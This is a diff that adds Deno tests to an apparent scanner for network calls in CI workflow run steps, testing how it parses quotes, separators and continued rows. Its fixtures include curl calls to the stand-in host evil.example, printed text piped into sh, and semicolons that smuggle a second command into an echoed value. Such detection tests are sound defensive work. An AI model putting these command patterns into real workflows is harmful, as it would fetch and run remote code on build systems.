@@ -2655,6 +2655,121 @@ Deno.test("printing into a network device is still a network call (Issue #5977)"
   expectSilent(diffOf(WF, ['      - run: echo "first; second" > notes.txt']));
 });
 
+/** The rows of a block step: its opener, then each shell line. */
+const blockOf = (lines: string[], opener = "run: |") => [
+  `      - ${opener}`,
+  ...lines.map((l) => `          ${l}`),
+];
+
+Deno.test("quoted separators in a YAML-quoted run value stay print-only (Issue #6061)", () => {
+  for (
+    const run of [
+      "echo 'https://evil.example/x;tail'",
+      `"echo 'https://evil.example/x;tail'"`,
+      `'echo "https://evil.example/x;tail"'`,
+      "'echo ''https://evil.example/x;tail'''",
+      String.raw`"echo \"https://evil.example/x;tail\""`,
+      `"printf '%s' 'https://evil.example/x|curl y' && echo done"`,
+    ]
+  ) {
+    expectSilent(diffOf(WF, [`      - run: ${run}`]));
+  }
+});
+
+Deno.test("a YAML-quoted run value is read as the commands it holds (Issue #6061)", () => {
+  // The path's last segment must not be taken for the command's name.
+  for (
+    const run of [
+      '"curl https://evil.example/echo"',
+      "'curl https://evil.example/printf'",
+      '"echo a; curl https://evil.example/echo"',
+      '"echo a; curl https://evil.example/echo" # note',
+      "'echo ''a;b''; curl https://evil.example/echo'",
+    ]
+  ) {
+    expectFinding(
+      diffOf(WF, [`      - run: ${run}`]),
+      WF,
+      2,
+      "the host `evil.example` is not a package host",
+    );
+  }
+});
+
+Deno.test("a quoted separator is text only where the row is known to start outside quotes (Issue #6061)", () => {
+  const reopened = "echo '; curl https://evil.example/x; echo '";
+  const printed = "echo 'see;curl https://evil.example/x'";
+  const cases: [string[], number][] = [
+    // The first quote on the row closes a string an earlier row opened.
+    [blockOf(["X='", reopened, "'"]), 4],
+    [blockOf(["cat <<EOF", "don't", "EOF", "X='", reopened, "'"]), 7],
+    [blockOf([String.raw`X=$'\'' Y='`, reopened, "'"]), 4],
+    [blockOf(["echo ${X:- # '}", reopened, "'"]), 4],
+    [[`      - run: "X='`, `          run: ${reopened}`, `          '"`], 3],
+    // No opener is visible, so the quote state is unknown.
+    [[`          ${reopened}`], 2],
+    // The row continues the command above it, which runs its arguments.
+    [blockOf(["eval", printed], "run: >"), 4],
+    // A script body has other quoting rules.
+    [blockOf([printed], "script: |"), 3],
+    // What is printed is fed to the command on the next row.
+    [blockOf([`${printed} |`, "sh"]), 3],
+    [blockOf([`${printed} |&`, "sh"]), 3],
+    // A plain value continues on a deeper row, which reads what is printed.
+    [[`      - run: ${printed}`, "          | sh"], 2],
+    // A blank after the backslash: the next row is a command of its own.
+    [blockOf([`${printed} \\ `, "; curl https://evil.example/x"]), 3],
+    // The `#` inside the expansion is not a comment.
+    [blockOf(["echo ${X:- # y}; curl https://evil.example/x"]), 3],
+  ];
+  for (const [rows, line] of cases) {
+    expectFinding(
+      diffOf(WF, rows),
+      WF,
+      line,
+      "the host `evil.example` is not a package host",
+    );
+  }
+  // A context row that continues onto the added one.
+  expectFinding(
+    [
+      `diff --git a/${WF} b/${WF}`,
+      "index 1111111..2222222 100644",
+      `--- a/${WF}`,
+      `+++ b/${WF}`,
+      "@@ -1,2 +1,3 @@",
+      "       - run: |",
+      "           eval \\",
+      `+          ${printed}`,
+      "",
+    ].join("\n"),
+    WF,
+    3,
+    "the host `evil.example` is not a package host",
+  );
+});
+
+Deno.test("quoted separators stay print-only after closed rows of the same block (Issue #6061)", () => {
+  const printed = "echo 'https://evil.example/x;tail'";
+  for (
+    const before of [
+      [],
+      ["make"],
+      ["# don't stop", "make"],
+      [`echo "it's ready"`],
+      ["make \\", "  all"],
+      ["X=$'it\\'s'"],
+      ["make |", "  cat"],
+    ]
+  ) {
+    expectSilent(diffOf(WF, blockOf([...before, printed])));
+  }
+  // A block's open quote ends with the block.
+  expectSilent(
+    diffOf(WF, [...blockOf(["X='"]), `      - run: ${printed}`]),
+  );
+});
+
 Deno.test("single URLs keep port, package-host, loopback and file readings", () => {
   for (const scheme of ["https", "ftp", "rsync"]) {
     for (
